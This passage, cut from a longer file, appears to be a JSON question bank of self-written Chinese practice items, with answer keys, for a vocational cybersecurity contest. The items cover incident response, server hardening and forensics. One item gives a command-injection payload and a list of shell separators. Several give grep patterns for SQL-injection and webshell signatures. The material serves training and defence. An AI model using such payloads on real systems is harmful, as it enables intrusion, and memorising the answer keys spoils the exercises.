分析先宏观后微观：协议分级和会话统计能立刻看出哪对 IP、哪种协议流量异常；锁定可疑会话后用显示过滤器缩小范围，再「追踪 TCP/HTTP 流」看完整请求——扫描、注入、webshell 交互大多在明文流里一目了然。","keyPoints":"过滤器背熟：ip.addr==、tcp.port==、http.request、dns；右键「追踪流 → TCP 流」看完整会话；统计菜单里的「会话」和「协议分级」是开局必看。","trap":"易错点：逐包翻既慢又容易漏；另外注意区分捕获过滤器（抓包前）和显示过滤器（分析时），分析阶段只用显示过滤器，不要重新抓。","source":"参考题型：通信数据分析取证（全国职业院校真题流量取证阶段同类题型）"},{"qkey":"sc-firewall","topic":"防火墙策略排错","qtype":"single","scene":"按题面要求在防火墙上放行：外网只能访问 DMZ 区 Web 服务器的 80/443，禁止访问其 22 端口。配完测试发现外网连 22 端口居然还能通。","stem":"最可能的故障原因和正确处理是？","options":["防火墙坏了，重启设备再测","策略是自上而下顺序匹配的：上面有一条宽泛的「允许」策略先命中了。应把拒绝 22 的策略移到允许策略之前，或把允许策略的目的端口收紧为 80/443","把 22 端口改成 2222 就安全了，不用改策略","再加一条允许全部的策略覆盖它"],"answer":[1],"explanation":"防火墙策略按从上到下的顺序匹配，命中第一条就不再往下走。宽泛的 permit any 在上面时，后面写得再细的拒绝也轮不到执行。排错先看策略命中顺序和命中计数，再调整顺序或收紧条件。","keyPoints":"排查口诀：先看顺序、再看命中计数、再看地址/端口对象是否选错。改完保存配置并复测：放行的通、禁止的断，才算完成。","trap":"易错点：改端口号不是策略修复，题面要求禁止就必须用策略拒绝；另外配完不保存（save）重启就丢，比赛里这是经典丢分点。","source":"参考题型：防火墙策略配置（新疆 2024 模块 A 企业基础设施安全）"},{"qkey":"sc-vlan-acl","topic":"VLAN / ACL 配置","qtype":"multi","scene":"三层交换机上划分了办公 VLAN 10（192.168.10.0/24）和财务 VLAN 20（192.168.20.0/24）。题面要求：办公网段可以访问财务网段的服务器，但禁止访问财务网段的其他主机。","stem":"下列哪些做法符合要求？（多选）","options":["给 VLAN 10、VLAN 20 分别配 VLANIF 网关地址，先保证三层互通基础在","在三层交换机上写 ACL：先 permit 办公网段到财务服务器单 IP，再 deny 办公网段到财务整个网段，按顺序下发到入方向","把财务主机都改到 VLAN 10 里，就不存在跨网段访问问题了","ACL 写完直接下发，不用先测连通性，出问题再说"],"answer":[0,1],"explanation":"跨 VLAN 访问控制的标准打法：先有三层互通（VLANIF 网关），再用 ACL 精细化——规则同样是顺序匹配，先放行到服务器的具体规则在前，拒绝到整个网段的规则在后，最后别忘了还有默认放行/拒绝的兜底要确认。","keyPoints":"顺序记牢：建 VLAN → 端口划入（access/trunk）→ 配 VLANIF 网关 → 写 ACL（先具体 permit，后网段 deny）→ 接口入方向调用 → ping/访问实测。","trap":"易错点：ACL 顺序反了会把服务器也一起拒掉；把财务主机挪进办公 VLAN 是改拓扑，不是做访问控制，题面不认。","source":"参考题型：三层交换机 VLAN/ACL（全国职业院校真题网络配置阶段同类题型）"},{"qkey":"sc-mysql","topic":"MySQL 加固","qtype":"multi","scene":"加固一台对业务提供服务的 MySQL 服务器，题面要求「按最小权限和最小暴露面加固，不能影响业务账号正常连接」。","stem":"下列哪些是正确的加固动作？（多选）","options":["删除匿名用户和 test 测试库，禁止 root 远程登录（root 只允许 localhost）","业务账号按库按权限授权：只给需要的 SELECT/INSERT/UPDATE，Host 限定为应用服务器 IP，不给 ALL PRIVILEGES ON *.*","把 3306 端口对全网段开放，方便各部门直连调试","给所有账号设置强口令，并定期用 mysql.user 表核查多余账号"],"answer":[0,1,3],"explanation":"数据库加固三原则：清冗余（匿名用户、test 库、多余账号）、限来源（Host 绑定、root 不远程、端口只对应用网段）、最小授权（按库按操作给权，坚决不给 *.* 全权）。","keyPoints":"常用语句：DROP USER ''@'localhost'; DROP DATABASE test; 授权用 GRANT SELECT,INSERT ON appdb.* TO 'app'@'应用IP' IDENTIFIED BY '强口令'; 改完 FLUSH PRIVILEGES。","trap":"易错点：3306 全网开放是送分反面教材；还有改授权前不确认业务账号的来源 IP，加固完业务连不上，比赛里这种「加固过度」同样扣分。","source":"参考题型：数据库服务器加固（全国职业院校真题服务器加固阶段同类题型）"},{"qkey":"sc-ssh","topic":"SSH 加固","qtype":"multi","scene":"一台 Linux 服务器的 /var/log/secure 里有上万条 Failed password，题面要求加固 SSH 并保留管理员从固定 IP 的正常登录。","stem":"下列哪些改法是对的？（多选）","options":["sshd_config 里设 PermitRootLogin no，禁止 root 直接远程登录，改用普通账号 + sudo","启用密钥登录后关闭密码登录：PasswordAuthentication no，并把管理员公钥放进 authorized_keys","用 AllowUsers / 防火墙只放行管理员固定 IP 访问 22 端口，并装 fail2ban 或设置登录失败锁定","把 SSH 端口改掉就万事大吉，其他配置都不用动"],"answer":[0,1,2],"explanation":"SSH 加固组合拳：禁 root 直登、密钥替代密码、来源 IP 限制、失败次数封禁，四件套缺一不可。改完必须先 sshd -t 校验配置、保留一个已登录会话验证新连接成功，再断开旧会话。","keyPoints":"改 /etc/ssh/sshd_config：PermitRootLogin no、PasswordAuthentication no、PubkeyAuthentication yes；systemctl restart sshd 前先 sshd -t；fail2ban 看 /var/log/fail2ban.log。","trap":"易错点：只改端口是「安全靠隐蔽」，爆破照样能扫到；最大的坑是关掉密码登录前没先放好公钥验证成功，直接把自己锁在门外。","source":"参考题型：Linux 服务加固（新疆 2024 模块 A / 全国职业院校真题加固阶段）"},{"qkey":"sc-win-event","topic":"Windows 事件日志","qtype":"single","scene":"一台 Windows Server 被怀疑遭爆破后成功登录。你打开事件查看器，要在「安全」日志里确认爆破行为和成功登录的账号、来源 IP。","stem":"应该重点看哪两个事件 ID？","options":["4625（登录失败）和 4624（登录成功），并按来源 IP 和目标账号筛选","1000（应用程序错误）和 7036（服务状态变化）","41（意外关机）和 6005（日志服务启动）","只看 4624，登录失败的不用看"],"answer":[0],"explanation":"Windows 登录审计的核心就是 4625/4624 这一对：短时间内大量 4625 说明在爆破，紧跟着一条 4624 成功、且来源 IP 相同，基本可以锁定入侵路径；再结合登录类型（类型 3 网络登录、类型 10 远程桌面）判断入口。","keyPoints":"必背事件 ID：4624 成功登录、4625 登录失败、4634 注销、4672 特权登录、4720 新建账号。筛选时看「源网络地址」和「登录类型」字段。","trap":"易错点：只看 4624 会漏掉爆破阶段，定不了性；另外安全日志会被覆盖或清除，事件 1102（审计日志被清除）本身就是重要入侵痕迹。","source":"参考题型：Windows 事件响应与取证（太原 2025 模块 A 事件响应）"},{"qkey":"sc-hash-integrity","topic":"文件完整性 / 哈希校验","qtype":"single","scene":"取证环节：你从被入侵主机上提取了一个可疑文件 evil.php 和一份内存镜像。裁判要求你证明移交的证据文件和原始提取时一模一样、没有被改动过。","stem":"正确的做法是？","options":["看文件大小和修改时间没变就够了","提取时立即计算文件的 SHA-256（或 MD5）哈希值并记录在取证单上，移交/分析前后各复算一次，两次哈希一致即证明完整","把文件复制三份，多数一致就认为没改","给文件改个名并设为只读，就能证明完整性"],"answer":[1],"explanation":"证据完整性靠哈希说话：提取瞬间算哈希并书面记录，之后每个环节复算比对。文件大小、时间戳都可以被伪造，复制多份也证明不了哪份是原件，只有哈希一致才构成完整的证据链。","keyPoints":"命令背熟：Linux 用 sha256sum 文件名；Windows 用 certutil -hashfile 文件名 SHA256 或 PowerShell 的 Get-FileHash。镜像文件同理，取证全程只读操作、原件封存、分析用副本。","trap":"易错点：直接在原盘/原文件上分析会改动访问时间甚至内容，破坏证据；MD5 已可碰撞，重要证据优先 SHA-256，比赛答题也优先选 SHA-256。","source":"参考题型：数字取证证据固定（太原 2025 模块 A 数字取证）"}],"scenarioNote":"题型结构参考太原 2025、新疆 2024 技术文件与全国职业院校技能大赛真题；题目为自编练习题，安徽第十一届正式技术文件尚未公布，不是官方原题。","tiku":[{"qkey":"tk1-attack-source","task":"task1","level":"日志分析 · 攻击源定位","scoring":"flag 提交","submitFormat":"flag{攻击者IP_首次异常时间}，如 flag{10.10.10.10_2026-11-18 03:14:22}（下划线分隔，时间中空格原样保留）","qtype":"single","scene":"WEB01 首页被篡改，你拿到事发前后 3 天的 Nginx access.log。日志里有好几个 IP 在扫描，但真正打进来的只有一个。关卡要求提交攻击者源 IP 和该 IP 最早出现异常请求的时间。","stem":"定位攻击源的正确打法是？","options":["按 IP 统计访问次数，次数最多的就是攻击者，取它第一条日志的时间","先找异常请求特征（注入、上传、webshell 访问、异常路径/参数）锁定成功利用链，再回溯该 IP 最早的异常请求时间","看日志最后一条记录的 IP，篡改首页的人最后才走","挑一个境外 IP 就行，扫描的肯定是攻击者"],"answer":[1],"explanation":"扫描 IP 很多，攻击者要靠「成功利用链」定性：同一个 IP 先探测、再注入/上传、后访问 webshell 或篡改页面，这条链串起来才是攻击源。首次异常时间取这条链上最早的异常请求，不是该 IP 第一次正常访问的时间。","keyPoints":"awk '{print $1}' access.log | sort | uniq -c | sort -nr 先看 IP 分布；grep -E 'union|select|\\.php\\?|upload|eval' access.log 找异常请求；锁定 IP 后 grep 该 IP 按时间排序找首条异常。","trap":"易错点：访问次数最多常是正常用户或扫描器；「首次异常」≠「首次出现」。提交时时间里的空格要原样保留，字段之间才是下划线。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-sqli-type","task":"task1","level":"Web 漏洞 · SQL 注入识别","scoring":"flag 提交","submitFormat":"flag{请求路径_注入类型}，如 flag{/news.php?id=1_联合查询注入}（类型四选一：联合查询注入 / 报错注入 / 布尔盲注 / 时间盲注）","qtype":"multi","scene":"access.log 里某参数被反复请求，URL 编码后能看到 SQL 关键字。你要定位注入点完整路径，并判定注入类型。日志片段里分别出现了 union select、extractvalue、and 1=1 / and 1=2、sleep(5) 等特征。","stem":"注入类型与日志特征的对应，哪些是对的？（多选）","options":["出现 union select 且响应体变大/状态码正常回显数据 → 联合查询注入","出现 extractvalue、updatexml、floor(rand()) 等函数 → 报错注入","同一参数 and 1=1 与 and 1=2 交替、响应长度规律变化 → 布尔盲注","出现 sleep()、benchmark()、waitfor delay 且响应时间被拉长 → 时间盲注"],"answer":[0,1,2,3],"explanation":"四种注入在日志里各有指纹：联合查询看 union select，报错看 extractvalue/updatexml，布尔盲注看真假条件成对出现，时间盲注看 sleep/benchmark 加响应耗时。先 URL 解码再判断，别被 %20、%27 之类编码骗过。","keyPoints":"grep -iE 'union|select|extractvalue|updatexml|sleep|benchmark|and%201' access.log；URL 解码可用 python3 -c 的 urllib.parse.unquote 批量处理；路径要带完整参数。","trap":"易错点：提交路径漏参数或把编码后的路径原样交上去；注入类型名称必须与题面四种写法一字不差。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-upload-locate","task":"task1","level":"日志分析 · 文件上传定位","scoring":"flag 提交","submitFormat":"flag{木马文件名_服务器绝对路径}","qtype":"single","scene":"攻击者通过上传功能传了木马。你手里有 access.log、error.log、php-fpm.log 三份日志，要提交上传成功的木马文件名和它在服务器上的绝对路径。","stem":"确认「上传成功」而不是「尝试上传」，最可靠的证据组合是？","options":["access.log 里有一条 POST 到上传接口，状态码 200 就够了","上传接口 POST 成功后，紧接着出现对某个新 PHP 文件的 GET/POST 访问且返回 200，再用 php-fpm.log / error.log 交叉确认落盘路径","error.log 里没有报错，就说明上传成功了","site/ 上传目录里随便挑一个 PHP 文件就是木马"],"answer":[1],"explanation":"POST 上传接口返回 200 可能只是页面正常响应。真正的成功证据是：上传后攻击者立刻访问了新文件且能执行（200 且有后续交互），三份日志时间对齐、路径对齐，才能定文件名和绝对路径。","keyPoints":"grep -E 'POST.*(upload|up\\.php)' access.log 找上传点；按时间看其后对 .php 文件的请求；php-fpm.log 查上传记录；绝对路径形如 /var/www/html/uploads/xxx.php，结合 site/ 目录结构拼。","trap":"易错点：提交相对路径（uploads/xxx.php）会被判错，要绝对路径；还有同名文件多个目录都有，必须靠日志落盘记录区分。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-abnormal-process","task":"task1","level":"进程分析 · 异常进程识别","scoring":"flag 提交","submitFormat":"flag{PID_PPID_可执行文件绝对路径}","qtype":"single","scene":"ps_aux.txt 是事发时刻 ps auxf 的进程快照。题面说异常进程「由 Web 服务派生、可执行文件位于站点目录」。快照里进程很多，名字看着都挺正常。","stem":"找这个异常进程应该盯什么？","options":["CPU 占用最高的进程","父子关系：父进程是 nginx/php-fpm 的子进程，且命令路径落在站点目录（如 /var/www/...）里的进程","启动时间最晚的进程","名字里带 sh 或 bash 的进程全是异常"],"answer":[1],"explanation":"ps auxf 的树形缩进就是为看父子关系：Web 服务正常只派生 worker/php-fpm 子进程，一旦它下面挂着可执行文件在站点目录的进程，基本就是 webshell 拉起的。进程名可以伪装，路径和父进程骗不了人。","keyPoints":"看 ps auxf 缩进层级找 nginx/php-fpm 的子进程；核对 CMD 列路径是否在站点目录；提交 PID、PPID、绝对路径三件套，顺序别反。","trap":"易错点：只报进程名不报路径、PID 与 PPID 写反；还有把 php-fpm 的正常 pool worker 当异常进程。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-code-audit-rce","task":"task1","level":"源码审计 · 命令执行","scoring":"flag 提交","submitFormat":"flag{文件路径_参数名_payload}（payload 须能执行 whoami 且回显结果）","qtype":"single","scene":"site/ 源码里某功能存在命令执行漏洞：参数未经过滤就拼进系统命令。你要定位漏洞文件与参数名，并提交一条能执行 whoami 且回显的完整 payload。","stem":"审计和构造 payload 的正确路径是？","options":["grep 搜 system/exec/shell_exec/passthru/popen，追参数来源（$_GET/$_POST）是否直接拼接，再用 ; 或 | 或 && 拼接 whoami 构造 payload","把 site/ 里所有 PHP 文件逐个打开通读一遍","payload 只要写 whoami 三个字就行，不用管原命令结构","先在堡垒服务器上把漏洞文件删了再慢慢审计"],"answer":[0],"explanation":"命令执行审计三步：搜危险函数 → 追参数是否可控且未过滤 → 看拼接方式选分隔符。原命令形如 ping $host 时，payload 用 127.0.0.1;whoami 或 127.0.0.1|whoami 这类完整形式，且要能回显（函数本身有回显或需 echo）。","keyPoints":"grep -rnE 'system|exec|shell_exec|passthru|popen|proc_open' site/；再 grep 参数名看 $_GET/$_POST 来源；分隔符备选：; | || && `whoami` $(whoami)。","trap":"易错点：payload 只写命令不写完整参数值、选了不回显的拼接方式；文件路径写相对还是绝对按题面示例，别漏参数名。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-persistence-clean","task":"task1","level":"后门排查 · 持久化清除","scoring":"平台 check 自动检测（堡垒服务器状态判分，不用交 flag）","submitFormat":"检测要点：/etc/crontab 与 /etc/cron.d/ 无攻击者条目；/etc/rc.local、/etc/systemd/system/ 无攻击者服务；/root/.ssh/authorized_keys 无攻击者公钥","qtype":"multi","scene":"攻击者在堡垒服务器留了持久化后门。先结合 etc_backup/ 里的 crontab、systemd 服务、rc.local、authorized_keys 备份定位，再到堡垒服务器上清除，平台自动检测服务器状态判分。","stem":"清除时哪些动作必须做？（多选）","options":["删 /etc/crontab 和 /etc/cron.d/ 里攻击者添加的计划任务条目","删 /etc/systemd/system/ 下攻击者服务文件并 systemctl daemon-reload，清理 /etc/rc.local 里的启动项","删 /root/.ssh/authorized_keys 里攻击者的公钥条目（保留正常管理员公钥）","把整个 /etc/crontab 和 authorized_keys 文件直接删掉最省事"],"answer":[0,1,2],"explanation":"持久化四件套：计划任务、systemd 服务、rc.local 启动项、SSH 公钥，缺一处 check 都不过。先用 etc_backup/ 备份比对出哪些是攻击者加的，只删攻击者条目，正常配置删了可能连带业务和登录一起出问题。","keyPoints":"逐处核查：cat /etc/crontab、ls /etc/cron.d/、ls /etc/systemd/system/、cat /etc/rc.local、cat /root/.ssh/authorized_keys；删服务后 systemctl daemon-reload；改完逐项复查一遍再交。","trap":"易错点：只删 crontab 漏了 systemd 或公钥；整文件删除误伤正常条目；删完不 daemon-reload，服务残留仍被检测到。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-webshell-clean","task":"task1","level":"WebShell 排查 · 文件清除","scoring":"平台 check 自动检测（堡垒服务器状态判分）","submitFormat":"检测要点：站点目录中与基线清单不一致的可执行 PHP 文件已全部清除；指定的隐藏 WebShell 路径不存在","qtype":"multi","scene":"攻击者在站点目录留了不止一个 WebShell，其中有以隐藏文件名存放的（如 .xxx.php）。要在堡垒服务器上全部删除，平台检测站点目录状态判分。","stem":"排查清除的正确做法是？（多选）","options":["ls -la 看隐藏文件，find 站点目录 -name '*.php' 与基线清单对比，找多出来的可执行 PHP","grep 搜 eval、assert、base64_decode、$_POST 等特征，确认文件无正常业务逻辑再删","只删日志里出现过的那个木马文件，其他没被访问过的肯定没事","删完后复查一遍：隐藏文件、上传目录、子目录都扫到，确认无残留"],"answer":[0,1,3],"explanation":"题面明确说「不止一个」且有隐藏文件名，普通 ls 看不到点开头文件，必须 ls -la + find 全量对比基线。没被日志记录的 webshell 恰恰是留作后手的，漏一个 check 就不过。","keyPoints":"find /站点目录 -name '*.php' 全量列；ls -laR 查隐藏文件；grep -rnE 'eval|assert|base64_decode' 定位特征；与基线清单 diff 后逐个删除并复查。","trap":"易错点：只删一个就收工；误删正常业务 PHP（先确认无业务逻辑再删）；忘了上传目录和深层子目录。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-malicious-account","task":"task1","level":"账号安全 · 恶意账号清除","scoring":"平台 check 自动检测（堡垒服务器状态判分）","submitFormat":"检测要点：/etc/passwd 无攻击者新增账号；/root/.ssh/authorized_keys 无攻击者公钥；/etc/sudoers.d/ 无异常授权","qtype":"multi","scene":"检查 etc_backup/ 的用户配置与登录凭据，判断攻击者是否新增账号或植入凭据。要在堡垒服务器上删除攻击者账号（含家目录）并清除其公钥，平台自动检测。","stem":"哪些位置必须查、必须清？（多选）","options":["/etc/passwd 与 /etc/shadow：找新增账号、UID 为 0 的异常账号，用 userdel -r 连家目录一起删","/root/.ssh/authorized_keys：删攻击者公钥","/etc/sudoers 与 /etc/sudoers.d/：查异常 sudo 授权并删除","只改 root 密码就行，新增账号留着不影响判分"],"answer":[0,1,2],"explanation":"账号后门三处：passwd 里的新增/UID0 账号、authorized_keys 里的公钥、sudoers.d 里的提权授权，检测要点写得明明白白。改 root 密码挡不住攻击者用自己的账号和公钥回来。","keyPoints":"awk -F: '$3==0' /etc/passwd 查 UID0；对比 etc_backup/ 找新增账号；userdel -r 账号名；ls /etc/sudoers.d/ 逐个看；公钥按注释/指纹区分管理员与攻击者。","trap":"易错点：删账号不删家目录（题面明确含家目录）；漏查 sudoers.d；把管理员公钥一起删了把自己锁在外面。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-trace-wipe","task":"task1","level":"日志分析 · 痕迹清除识别","scoring":"flag 提交","submitFormat":"flag{时间点_源IP}，时间格式如 2026-11-18 04:00:00","qtype":"single","scene":"攻击者入侵后清理过部分日志。你要对比 auth.log 与 wtmp.txt（last 导出），找出登录记录缺失或被截断的时间段起点，并提交 auth.log 中该时段前后最后一条成功登录记录的源 IP。","stem":"识别「痕迹被清除」的关键证据是？","options":["auth.log 文件特别大","两份记录对不上：wtmp 里有登录会话、auth.log 对应时段却空白或时间跳变，缺口起点就是截断点","日志里出现 Failed password 就是被清除了","只要日志里有 root 登录就说明被清除过"],"answer":[1],"explanation":"单看一份日志看不出「缺了什么」，必须交叉对比：wtmp 记录登录会话，auth.log 记录认证过程，两边时间线对齐后出现的空白段/跳变点就是被截断的位置。再取缺口前后最后一条成功登录的源 IP 锁定攻击者。","keyPoints":"last 对照 wtmp.txt 看会话时间；grep 'Accepted' auth.log 列成功登录；按时间排序找跳变缺口；注意时区与日志轮转（logrotate）造成的正常断点别误判。","trap":"易错点：把日志轮转的正常切换当截断；源 IP 取成了失败登录的 IP，题面要的是成功登录记录的源 IP。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-sample-fingerprint","task":"task1","level":"文件分析 · 样本指纹","scoring":"flag 提交","submitFormat":"flag{MD5_文件类型}，文件类型如 PHP script / ELF 可执行文件 / Zip archive","qtype":"single","scene":"对关卡中发现的木马文件计算 MD5，并判断文件类型。文件扩展名看着像图片，但你怀疑它在伪装。","stem":"正确做法是？","options":["看扩展名定类型，MD5 用在线网站算","md5sum 算哈希，file 命令看真实类型（读文件头魔数），扩展名不作数","双击打开看看能不能运行","只报 MD5 就行，类型随便写"],"answer":[1],"explanation":"样本指纹就是 MD5 + 真实类型。file 命令读文件头判断类型，伪装成 .jpg 的 PHP/ELF 一眼看穿。MD5 必须对原始文件计算，复制改名不影响，但内容动一个字节哈希全变。","keyPoints":"md5sum 文件名；file 文件名；需要时 xxd 文件名 | head 看文件头魔数（如 ELF 是 7f 45 4c 46，Zip 是 50 4b）。","trap":"易错点：MD5 大小写与题面要求不一致、把 file 输出照抄错词；对解压/改过的文件算哈希而不是原样本。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-attack-timeline","task":"task1","level":"事件研判 · 攻击时间线","scoring":"flag 提交","submitFormat":"flag{2026-11-18 HH:MM:SS}（攻击链中「获取服务器权限」动作的时间点）","qtype":"single","scene":"综合 access.log、php-fpm.log、auth.log 与 ps_aux.txt，还原攻击者从首次探测到篡改首页的关键步骤。关卡只要一个时间点：「获取服务器权限」那一刻。","stem":"哪个事件才算「获取服务器权限」？","options":["攻击者第一次扫描探测的时间","webshell 首次被成功访问执行 / 反弹连接建立 / 异常进程被拉起的时间，即从「能打」变成「已控」的那一步","首页被篡改、黑链出现的时间","攻击者最后一次访问日志的时间"],"answer":[1],"explanation":"攻击链分阶段：探测 → 漏洞利用 → 获取权限 → 持久化 → 篡改。获取权限的标志是 webshell 首次执行成功、异常进程出现或登录成功，不是扫描开始，也不是最后篡改。用四份素材的时间互相印证锁定这一刻。","keyPoints":"按时间合并四份素材关键事件：access.log 找 webshell 首访、ps_aux.txt 看异常进程启动、auth.log 看登录成功、php-fpm.log 看上传落盘，取「已控」首证时间。","trap":"易错点：把首次探测或篡改时间当得权时间；各日志时区/格式不统一就直接比大小。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-file-integrity","task":"task1","level":"影响范围 · 文件完整性","scoring":"flag 提交","submitFormat":"flag{被篡改或新增的PHP文件数量}","qtype":"single","scene":"site/.baseline.md5 记录了原站点各文件的 MD5。你要对比 site/ 目录与基线，找出被篡改或新增的 PHP 文件数量，评估影响范围。","stem":"统计数量时最容易漏的是什么？","options":["基线里有、现在 MD5 对不上的被篡改文件，用 md5sum -c 就能全查出来，不会漏","新增文件：它们不在基线清单里，md5sum -c 查不到，必须把目录实际 PHP 清单与基线清单做差集单独数","被删除的文件也要算进篡改数量","图片文件也要一起统计"],"answer":[1],"explanation":"md5sum -c 只能验基线里登记过的文件（查篡改），攻击者新增的 webshell 根本不在基线里，必须另做差集：实际文件清单减基线清单。题面问的是「被篡改或新增的 PHP 文件数量」，两类相加，只数 PHP。","keyPoints":"cd site && md5sum -c .baseline.md5 2>/dev/null | grep FAILED 数篡改；find . -name '*.php' 与基线清单 comm 差集数新增；两数相加。","trap":"易错点：只跑 md5sum -c 就交数，漏掉新增 webshell；把非 PHP 文件或被删文件算进去。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-hardening","task":"task1","level":"安全加固 · 配置与代码","scoring":"平台 check 自动检测（堡垒服务器状态判分）","submitFormat":"检测要点：disable_functions 含 exec、system、shell_exec、passthru；上传目录已配置禁止 PHP 解析；站点代码无字符串拼接 SQL","qtype":"multi","scene":"在堡垒服务器上针对 SQL 注入与文件上传两类漏洞做配置与代码层修复，平台检测服务器状态判分。检测要点三条写在题面里。","stem":"哪些修复动作是对的？（多选）","options":["/etc/php.ini 的 disable_functions 加入 exec、system、shell_exec、passthru，并重启 php-fpm 生效","Web 上传目录配置禁止脚本解析执行（如 Nginx location 匹配上传目录拒绝 .php，或目录下放禁止执行的配置）","把拼接 SQL 的代码改为参数化查询（PDO prepare + 绑定参数），清掉字符串拼接","把上传目录权限改成 777，方便业务上传"],"answer":[0,1,2],"explanation":"三条检测要点对应三个动作：禁用命令执行函数、上传目录禁解析、SQL 参数化。改完 php.ini 必须重启 php-fpm 才生效；参数化查询要真改代码，check 会扫站点代码里还有没有拼接 SQL。","keyPoints":"grep disable_functions /etc/php.ini 确认四函数齐全；systemctl restart php-fpm；上传目录禁解析后实测访问测试 php 应被拒绝/下载；代码里 grep 拼接 SQL 的痕迹（. $_GET 之类）清干净。","trap":"易错点：改了 php.ini 不重启服务；disable_functions 漏写一个函数；只改一处 SQL 拼接、漏了其他文件。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-service-recovery","task":"task1","level":"业务恢复 · 服务验证","scoring":"平台 check 自动检测（堡垒服务器状态判分）","submitFormat":"检测要点：首页文件与备份 MD5 一致；访问首页返回 HTTP 200；首页不含黑链关键字","qtype":"single","scene":"将被篡改的首页恢复为原始内容（备份在 site/backup/index.php.bak），并确认 Web 服务恢复正常，平台自动检测。","stem":"恢复的正确顺序与验证是？","options":["直接把备份覆盖回去就完事，不用验证","确认 webshell/后门已清除 → 用备份恢复首页 → md5sum 对比备份一致 → curl 访问首页确认 200 且无黑链关键字","先恢复首页上线，再慢慢清后门","把首页改成空白页，黑链自然没了"],"answer":[1],"explanation":"先清后门再恢复，否则攻击者分分钟再篡改。恢复后三重验证对着检测要点来：MD5 与备份一致、HTTP 200、无黑链关键字。空白页过不了 MD5 一致这一关。","keyPoints":"cp site/backup/index.php.bak 首页路径；md5sum 首页 备份 对比；curl -I http://127.0.0.1/ 看状态码；curl 首页 | grep 黑链关键字确认干净。","trap":"易错点：覆盖错路径（恢复到备份目录而不是站点根）；文件权限/属主不对导致 403；没清后门就恢复，检测前又被改回去。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk1-report-elements","task":"task1","level":"应急处置 · 报告要素","scoring":"flag 提交","submitFormat":"flag{要素1_要素2_要素3_要素4}（按事件概述、影响范围、处置过程、整改建议归类）","qtype":"single","scene":"作为事件响应人员提交可交付的应急处置结论，关卡要求列出报告必须包含的四项核心要素名称。","stem":"四项要素的正确组合是？","options":["事件概述、影响范围、处置过程、整改建议","攻击者姓名、攻击者地址、损失金额、处罚建议","服务器型号、机房位置、值班人员、天气情况","漏洞编号、补丁链接、杀毒软件、防火墙品牌"],"answer":[0],"explanation":"应急报告四要素：发生了什么（事件概述）、波及多大（影响范围）、怎么处置的（处置过程）、以后怎么防（整改建议）。题面已给出归类口径，照顺序提交即可，这类题是送分题，别想复杂。","keyPoints":"背四要素顺序：概述 → 范围 → 过程 → 建议。写真实报告时每项都要落到证据：时间线、受影响资产、清除清单、加固措施。","trap":"易错点：要素顺序写反或自创说法与题面归类不一致；下划线分隔别写成空格或逗号。","source":"参考题库任务一关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-mem-sysinfo","task":"task2","level":"内存取证 · 系统信息","scoring":"flag 提交","submitFormat":"flag{镜像制作时间_内核版本_主机名}，如 flag{2026-11-20 09:30:00_5.15.0-91-generic_srv-fin-01}（时间中空格原样保留）","qtype":"single","scene":"财务服务器 SRV-FIN-01（Ubuntu 22.04，内核 5.15）的内存镜像 memdump.lime（LiME 格式）交到你手上。第一关：提交镜像制作时间、内核版本、主机名。","stem":"用 Volatility 分析 Linux 内存镜像，第一步应该做什么？","options":["直接 strings 镜像搜 flag","先确认镜像的系统信息：Volatility 3 用 banners.Banners 看内核版本，再用 linux.pslist 等插件验证 profile/符号表匹配，主机名与制作时间从镜像元信息和系统信息里取","把镜像挂载成磁盘翻目录","先删掉镜像里的可疑进程"],"answer":[1],"explanation":"Linux 内存取证先定版本：内核版本决定符号表，符号表错了后面 pslist 全是乱码。banners 能给出内核版本字符串，主机名和制作时间结合镜像信息确认，三项对齐再往下做恶意进程。","keyPoints":"vol -f memdump.lime banners.Banners；vol -f memdump.lime linux.pslist 验证能列进程；主机名也可从 linux 插件输出或 strings 里交叉确认。提交格式三段下划线分隔。","trap":"易错点：内核版本抄成题面写的 5.15 大版本，要镜像里的完整版本（如 5.15.0-91-generic）；主机名大小写照镜像原文。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-mem-malproc","task":"task2","level":"内存取证 · 恶意进程","scoring":"flag 提交","submitFormat":"flag{PID_进程名_可执行文件完整路径}","qtype":"single","scene":"在内存镜像中定位恶意进程，提交 PID、进程名和可执行文件完整路径。pslist 里进程不少，有几个名字看着像系统进程。","stem":"判定哪个是恶意进程，靠什么？","options":["名字最长的那个","交叉看：路径在 /tmp、/dev/shm 等异常目录，父进程关系不合理（如被 Web/普通进程拉起），再结合外连和命令行参数确认","PID 最大的那个，肯定是最后启动的恶意程序","内存占用最高的那个"],"answer":[1],"explanation":"恶意进程常伪装成系统进程名，判定靠路径+父子关系+行为：可执行文件落在 /tmp 之类临时目录、父进程不该是它、还带外连，几条凑齐才定性。psscan 还能扫出被隐藏/已退出的进程残留。","keyPoints":"linux.pslist 列进程、linux.pstree 看父子、linux.psscan 找隐藏进程；对可疑 PID 看命令行参数与可执行路径；与样本 sample.elf 的路径互相印证（样本从 /tmp 提取）。","trap":"易错点：被进程名骗过（伪装成 kworker/sshd 之类）；只交进程名不交完整路径；PID 抄错一位全关白做。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-mem-c2","task":"task2","level":"内存取证 · C2 